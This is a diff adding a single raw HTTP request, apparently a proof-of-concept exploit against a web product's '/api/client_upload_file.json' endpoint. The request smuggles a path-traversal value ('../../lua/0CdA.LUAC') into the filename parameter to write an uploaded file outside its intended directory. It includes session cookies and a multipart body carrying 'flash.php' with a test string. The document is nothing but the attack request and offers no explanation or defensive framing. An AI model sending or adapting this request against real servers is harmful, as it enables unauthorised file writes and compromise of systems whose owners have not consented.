@@ -1,0 +1,12 @@
+POST /api/client_upload_file.json?mid=202cb962ac59075b964b07152d234b10&md5=3cb95cfbe1035bce8c448fcaf80fe7d9&filename=../../lua/0CdA.LUAC HTTP/1.1
+Host: 
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryLx7ATxHThfk91oxQ
+Cookie: SKYLARe6721bd9ccd89f1a7ee7d79d35=71jm0o74c4k934fqechjeau0f7; YII_CSRF_TOKEN=74eae12048c53a096d8053873d9462ad07f1c51cs%3A40%3A%228a2d2746bb28b7bb46f038160b5e2c6d5b095d64%22%3B
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+
+------WebKitFormBoundaryLx7ATxHThfk91oxQ
+Content-Disposition: form-data; name="file"; filename="flash.php"
+Content-Type: application/xxxx
+
+hello,world
+------WebKitFormBoundaryLx7ATxHThfk91oxQ--
